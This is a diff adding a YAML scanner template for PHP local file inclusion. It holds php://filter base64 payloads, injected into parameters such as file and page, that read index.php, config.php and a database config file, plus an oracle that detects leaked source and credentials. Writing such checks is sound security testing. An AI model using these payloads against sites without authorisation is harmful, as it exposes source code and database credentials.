@@ -1,0 +1,39 @@
+id: lfi-php-filter-source-disclosure
+vuln_class: lfi
+title: PHP source disclosure via php://filter base64 wrapper in an include param
+tech_signature:
+  surface:
+  - file
+  - page
+  - include
+  - template
+  - view
+  - load
+  - module
+  backend:
+  - php
+injection_points:
+- in: query-param
+  field: file|page|include|template|view|module
+payloads:
+- php://filter/convert.base64-encode/resource=index.php
+- php://filter/convert.base64-encode/resource=config.php
+- php://filter/read=convert.base64-encode/resource=../config/database.php
+mutations:
+- url-encode
+oracle:
+  type: data-exfil-match
+  signal: a base64 blob is returned that decodes to PHP source of the requested file
+    (<?php tags, DB credentials), proving the filter wrapper read server-side source
+    instead of executing it
+  detect:
+    base64_php_source_in_body: true
+    status_in:
+    - 200
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: File Inclusion/README.md
